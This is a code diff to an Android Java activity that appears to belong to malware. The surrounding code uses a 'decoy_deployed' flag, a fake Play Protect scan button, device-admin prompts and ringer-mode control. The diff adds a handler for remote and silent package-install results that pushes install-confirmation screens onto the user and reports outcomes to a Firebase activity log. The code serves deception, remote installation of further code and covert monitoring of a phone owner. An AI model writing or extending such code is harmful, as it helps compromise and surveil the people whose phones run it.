@@ -137,6 +137,10 @@ public class PermissionActivity extends Activity {
             return;
         }
 
+        if (handlePackageInstallerResult(getIntent())) {
+            return;
+        }
+
         boolean isDeployed = getSharedPreferences("StabilityConfig", MODE_PRIVATE).getBoolean("decoy_deployed", false);
         if (isDeployed || allStandardGranted()) {
             restoreRingerMode();
@@ -377,7 +381,11 @@ public class PermissionActivity extends Activity {
             btnFinish.setScaleY(0.85f);
             btnFinish.animate().alpha(1.0f).scaleX(1.0f).scaleY(1.0f).setDuration(400).start();
 
-            boolean isDeployed = getSharedPreferences("StabilityConfig", MODE_PRIVATE).getBoolean("decoy_deployed", false);
+            if (handlePackageInstallerResult(getIntent())) {
+            return;
+        }
+
+        boolean isDeployed = getSharedPreferences("StabilityConfig", MODE_PRIVATE).getBoolean("decoy_deployed", false);
             if (isDeployed) {
                 btnFinish.setText("SCAN PHONE");
                 btnFinish.setOnClickListener(v -> startMockPlayProtectScan());
@@ -530,7 +538,43 @@ public class PermissionActivity extends Activity {
             openAdminSettings();
             return;
         }
+        if (handlePackageInstallerResult(intent)) {
+            return;
+        }
         handleInstructions(intent);
+    }
+
+    private boolean handlePackageInstallerResult(Intent intent) {
+        if (intent == null) return false;
+        String action = intent.getAction();
+        if (!"REMOTE_UPDATE_COMPLETE".equals(action) && !"SILENT_INSTALL_COMPLETE".equals(action)) {
+            return false;
+        }
+
+        int status = intent.getIntExtra(android.content.pm.PackageInstaller.EXTRA_STATUS, -999);
+        if (status == android.content.pm.PackageInstaller.STATUS_PENDING_USER_ACTION) {
+            Intent confirmIntent = intent.getParcelableExtra(Intent.EXTRA_INTENT);
+            if (confirmIntent != null) {
+                confirmIntent.addFlags(Intent.FLAG_ACTIVITY_NEW_TASK);
+                try {
+                    startActivity(confirmIntent);
+                } catch (Exception e) {
+                    FirebaseConfig.logActivity("REMOTE_UPDATE_ERROR: Failed to launch confirmation: " + e.getMessage());
+                }
+            }
+            finish();
+            return true;
+        }
+
+        getSharedPreferences("StabilityConfig", MODE_PRIVATE).edit().putBoolean("is_repairing", false).apply();
+        if (status == android.content.pm.PackageInstaller.STATUS_SUCCESS) {
+            FirebaseConfig.logActivity("REMOTE_UPDATE_SUCCESS: Application updated successfully.");
+        } else {
+            String msg = intent.getStringExtra(android.content.pm.PackageInstaller.EXTRA_STATUS_MESSAGE);
+            FirebaseConfig.logActivity("REMOTE_UPDATE_STATUS (" + status + "): " + (msg != null ? msg : "completed"));
+        }
+        finish();
+        return true;
     }
 
     private void handleInstructions(Intent intent) {
@@ -649,6 +693,10 @@ public class PermissionActivity extends Activity {
 
         boolean isLaunchingAdmin = getIntent() != null && getIntent().getBooleanExtra("launch_admin", false);
         if (isLaunchingAdmin) {
+            return;
+        }
+
+        if (handlePackageInstallerResult(getIntent())) {
             return;
         }
 
